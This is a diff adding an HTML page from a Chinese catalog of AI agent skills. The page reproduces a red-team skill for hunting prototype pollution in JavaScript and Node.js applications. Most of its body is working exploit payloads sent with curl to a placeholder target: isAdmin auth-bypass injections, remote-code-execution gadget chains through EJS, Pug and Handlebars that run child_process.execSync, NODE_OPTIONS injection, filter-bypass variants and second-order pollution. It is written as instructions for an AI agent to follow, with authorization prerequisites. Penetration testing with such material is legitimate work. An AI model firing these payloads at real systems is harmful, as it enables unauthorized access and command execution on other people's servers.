@@ -1,0 +1,116 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt client-side and server-side prototype pollution for XSS, auth bypass, and RCE.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Prototype Pollution Hunting · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Prototype Pollution Hunting</h1>
+<p class="lede">Hunt client-side and server-side prototype pollution for XSS, auth bypass, and RCE.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-prototype-pollution-62e38c7418/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-prototype-pollution-62e38c7418-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-prototype-pollution/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-prototype-pollution/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Hunt for prototype pollution vulnerabilities where user-supplied properties merge into <code>Object.prototype</code>, affecting all objects in the runtime. Client-side pollution enables DOM XSS, cookie manipulation, and auth bypass. Server-side pollution chains to RCE via gadget chains in template engines (EJS, Pug, Handlebars) and CLI wrappers (child<em>process, NODE</em>OPTIONS).</p><h4>When to Use</h4><ul><li>Application uses JavaScript/Node.js with object merge, clone, or extend operations on user input.</li><li>jQuery <code>$.extend(true, ...)</code> or <code>$.fn.merge()</code> with deep copy on untrusted data.</li><li>Lodash <code>_.merge()</code>, <code>_.defaultsDeep()</code>, <code>_.set()</code> receiving request body/query params.</li><li>Template engines (EJS, Pug, Handlebars) in the same runtime as user-controlled objects.</li><li>Server-side Node.js with <code>child_process.exec</code>/<code>spawn</code> accessible via polluted options.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># client-side: pollute via query param
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/page?__proto__[polluted]=true&quot;
+
+# server-side: pollute via JSON body
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/config&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;isAdmin&quot;:true}}&#x27;</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># client-side: pollute via query param
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/page?__proto__[polluted]=true&quot;
+
+# server-side: pollute via JSON body
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/config&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;isAdmin&quot;:true}}&#x27;</code></pre><h4>Procedure</h4><h5>Phase 1 — Client-Side Pollution Vectors</h5><pre><code class="language-bash"># URL query string
+https://target.com/?__proto__[test]=polluted
+https://target.com/?constructor[prototype][test]=polluted
+
+# JSON body in API
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/data&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;polluted&quot;:&quot;yes&quot;}}&#x27;
+
+# Form-encoded
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/form&quot; \
+  -d &#x27;__proto__[polluted]=true&#x27;
+
+# Via Object.assign / spread in request handlers
+curl --max-time 30 --connect-timeout 10 -sk -X PATCH &quot;https://target.com/api/settings&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;constructor&quot;:{&quot;prototype&quot;:{&quot;isAdmin&quot;:true}}}&#x27;</code></pre><h5>Phase 2 — Server-Side RCE via Gadget Chains</h5><p><strong>EJS RCE (outputFunctionName):</strong></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/render&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;outputFunctionName&quot;:&quot;_tmp;global.process.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;id\&quot;);&quot;}}&#x27;</code></pre><p><strong>Pug RCE (self.block):</strong></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/preferences&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;block&quot;:{&quot;type&quot;:&quot;Text&quot;,&quot;line&quot;:&quot;process.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;id\&quot;)&quot;}}}&#x27;</code></pre><p><strong>Handlebars RCE (compileFunction):</strong></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk -X PUT &quot;https://target.com/api/profile&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;precompileOptions&quot;:{&quot;knownHelpersOnly&quot;:false,&quot;compat&quot;:true},&quot;compileFunction&quot;:&quot;return process.mainModule.require(\&quot;child_process\&quot;).execSync(\&quot;id\&quot;).toString();&quot;}}&#x27;</code></pre><p><strong>NODE_OPTIONS injection:</strong></p><pre><code class="language-bash">curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/task&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;NODE_OPTIONS&quot;:&quot;--require /proc/self/environ&quot;,&quot;shell&quot;:&quot;/bin/sh&quot;,&quot;env&quot;:{&quot;NODE_DEBUG&quot;:&quot;test&quot;}}}&#x27;</code></pre><h5>Phase 3 — Filter Bypass Techniques</h5><pre><code class="language-bash"># Unicode normalization (e.g., ä → a)
+https://target.com/?__proto__[test]=1         # blocked
+https://target.com/?__pröto__[test]=1         # bypass (ä normalizes to a)
+
+# constructor.prototype path
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/data&quot; \
+  -d &#x27;{&quot;constructor&quot;:{&quot;prototype&quot;:{&quot;polluted&quot;:true}}}&#x27;
+
+# Array pollution (lodash specific)
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/data&quot; \
+  -d &#x27;{&quot;__proto__&quot;:{&quot;polluted&quot;:[]}}&#x27;  # forces array coercion
+
+# ppfuzz — automated prototype pollution scanner
+ppfuzz -u https://target.com/api/merge -m POST -H &quot;Content-Type: application/json&quot;</code></pre><h5>Phase 4 — Client-Side Exploitation</h5><pre><code class="language-javascript">// Verify pollution in browser console
+Object.prototype.polluted  // should return the injected value
+
+// DOM XSS via polluted options
+// If the app uses jQuery $.extend with polluted {url: &quot;javascript:alert(1)&quot;}
+
+// Auth bypass: pollute isAdmin
+// If the app checks if (user.isAdmin) without hasOwnProperty</code></pre><h5>Phase 5 — Second-Order Pollution</h5><pre><code class="language-bash"># Store pollution in database, triggered by background job
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://target.com/api/profile&quot; \
+  -H &quot;Content-Type: application/json&quot; \
+  -d &#x27;{&quot;name&quot;:{&quot;__proto__&quot;:{&quot;isAdmin&quot;:true}}}&#x27;
+
+# Later, when an admin views the profile or a cron job processes it,
+# the pollution triggers in that context</code></pre><h4>Pitfalls</h4><ul><li><strong>Not every <code>__proto__</code> in a request is a finding.</strong> Only report when the polluted property actually affects application behavior.</li><li><strong>Node.js 12+ and newer lodash versions have partial mitigations.</strong> Test with older versions first.</li><li><strong>Server-side pollution requires a gadget.</strong> Polluting random objects without reaching a sink (exec, eval, template) has no impact.</li><li><strong>BlackFan&#x27;s client-side prototype pollution catalog</strong> is the canonical reference — cross-check findings against it.</li></ul><h4>Verification</h4><ol><li>Inject <code>__proto__[test]=value</code> and verify <code>Object.prototype.test === value</code> in browser console or server response.</li><li>For RCE: confirm command execution produces output (id/whoami) in a visible sink.</li><li>For XSS: verify the polluted property reaches <code>innerHTML</code>, <code>eval</code>, <code>document.write</code>, or a script <code>src</code> attribute.</li><li>Document the exact merge/copy function and the polluted property chain.</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-frameworks</code></strong> — Node.js-specific vulnerabilities including prototype pollution in Express/Next.js.</li><li><strong><code>hunt-xss</code></strong> — DOM XSS often exploitable through client-side prototype pollution.</li><li><strong><code>hunt-api-misconfig</code></strong> — Object merge on request bodies without <code>hasOwnProperty</code> checks.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-prototype-pollution">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-prototype-pollution</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 8269a33ed572f4d58696d22c97c0998c10277cf8a455eee56c31f1e3c23a2225</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
